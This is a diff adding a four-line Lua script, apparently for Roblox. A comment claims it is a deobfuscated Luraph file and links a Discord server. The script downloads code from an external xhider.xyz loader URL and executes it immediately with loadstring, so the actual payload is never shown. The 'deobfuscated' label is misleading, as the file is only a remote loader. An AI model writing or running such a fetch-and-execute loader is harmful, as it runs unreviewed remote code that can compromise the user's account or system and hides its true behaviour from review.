@@ -1,0 +1,4 @@
+-- This Luraph v14.9 file was deobfuscated in https://discord.gg/CD3WtGvTU3
+
+local response = game:HttpGet("https://api.xhider.xyz/files/v4/loaders/6ed409e7667bddbdc58a9ea762323b70.lua")
+loadstring(response)()
